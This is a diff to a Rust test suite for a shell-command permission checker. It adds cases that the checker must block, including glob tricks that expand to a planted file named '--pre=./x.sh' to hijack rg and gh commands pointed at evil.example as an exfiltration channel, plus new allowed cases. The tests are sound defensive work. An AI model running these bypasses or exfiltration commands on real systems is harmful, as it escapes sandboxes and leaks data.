@@ -222,6 +222,13 @@ const BYPASSES: &[(&str, Want)] = &[
     ("ruby -e 1", CNA),
     ("osascript -e x", CNA),
     (r#"awk 'BEGIN{system("x")}'"#, CNA),
+    // A glob whose first character is not a plain literal expands to any
+    // name, including a checked-out file called `--pre=./x.sh`.
+    (r#"rg x ""*"#, CNA),
+    ("rg x ''*", CNA),
+    ("rg -e -*", CNA),
+    (r#"find ""*"#, CNA),
+    (r"rg x \\*", CNA),
     // Parser differentials: a line continuation after an escaped backslash,
     // and a `#` the shell would read as a comment start.
     ("gh pr view 1 \\\\\ngh pr review 1", ANY),
@@ -353,6 +360,20 @@ const GIT_DENIED: &[(&str, Want)] = &[
     ("git clone ssh://github.com/o/r wt/x", CNA),
     ("git clone https://evil.example/x wt/x", CNA),
     ("git clone https://github.com.evil.example/o/r wt/x", CNA),
+    // gh reads aimed at another host (an exfiltration channel).
+    ("gh pr view 1 --repo evil.example/o/r", CNA),
+    ("gh pr view 1 --repo=evil.example/o/r", CNA),
+    ("gh pr view 1 -R evil.example/o/r", CNA),
+    ("gh pr view 1 -Revil.example/o/r", CNA),
+    ("gh pr diff 1 -R git@evil.example:o/r", CNA),
+    ("gh pr view https://evil.example/o/r/pull/1", CNA),
+    (
+        "gh pr checks http://github.com.evil.example/o/r/pull/1",
+        CNA,
+    ),
+    ("gh run view 9 --repo evil.example/o/r", CNA),
+    ("gh repo view evil.example/o/r", CNA),
+    ("gh repo view https://evil.example/o/r", CNA),
     // `cd` that leaves the scratch directory: options, a directory-stack
     // entry, and a bare name CDPATH or a zsh named directory could resolve.
     ("cd -P", CNA),
@@ -477,6 +498,12 @@ const ALLOWED: &[(&str, Want)] = &[
     ("cd <scratch>/wt", ALLOW),
     ("cd ./wt/pr1 && git log -1", ALLOW),
     ("cd .", ALLOW),
+    ("gh pr view 1 -R o/r", ALLOW),
+    ("gh pr view 1 --repo=o/r --json title", ALLOW),
+    ("gh pr view https://github.com/o/r/pull/1", ALLOW),
+    ("gh repo view o/r --json name", ALLOW),
+    ("ls src/*.rs", ALLOW),
+    ("rg -n foo src/a*", ALLOW),
     ("sed -n '1,20p' f", ALLOW),
     ("sed -n '/fn main/p' f", ALLOW),
     ("sed -n -e '5p' f", ALLOW),
